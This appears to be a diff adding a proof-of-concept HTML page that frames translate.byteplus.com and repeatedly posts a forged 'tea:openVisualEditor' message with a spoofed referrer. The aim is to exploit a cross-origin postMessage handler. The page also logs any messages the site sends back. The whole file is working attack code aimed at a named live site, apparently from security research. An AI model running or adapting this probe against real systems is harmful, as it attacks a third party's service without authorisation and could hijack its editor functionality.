@@ -1,0 +1,38 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>translate.byteplus.com Tea visual-editor cross-origin handler PoC</title>
+<h1>Cross-origin postMessage to translate.byteplus.com Tea visual-editor handler</h1>
+<p>Origin: <span id="o"></span></p>
+<p>Framing https://translate.byteplus.com/ and sending tea:openVisualEditor with attacker referrer after consent cookies are present.</p>
+<pre id="log"></pre>
+<iframe id="f" src="https://translate.byteplus.com/" width="800" height="500"></iframe>
+<script>
+const logEl = document.getElementById('log');
+document.getElementById('o').textContent = location.origin;
+function log(m){ logEl.textContent += JSON.stringify(m) + "\n"; }
+const seen = [];
+window.addEventListener('message', function(e){
+  let d = e.data;
+  if (typeof d === 'string' && d.length < 4000) { /* keep string */ }
+  seen.push({origin:e.origin, data:d});
+  log({from:e.origin, data:d});
+});
+const f = document.getElementById('f');
+function send(){
+  const payload = {
+    type: 'tea:openVisualEditor',
+    referrer: {apiDomain:'https://console.byteplus.com', rangersDomain:'https://console.byteplus.com', sys:'finder'},
+    lang: 'en_US',
+    version: 'poc'
+  };
+  try { f.contentWindow.postMessage(JSON.stringify(payload), '*'); log({sent:payload}); } catch(e){ log({err:String(e)}); }
+}
+f.addEventListener('load', function(){
+  log({iframeLoaded:true});
+  send();
+  setTimeout(send, 3000);
+  setTimeout(send, 6000);
+});
+setTimeout(function(){ try{ send(); }catch(e){} }, 9000);
+</script>
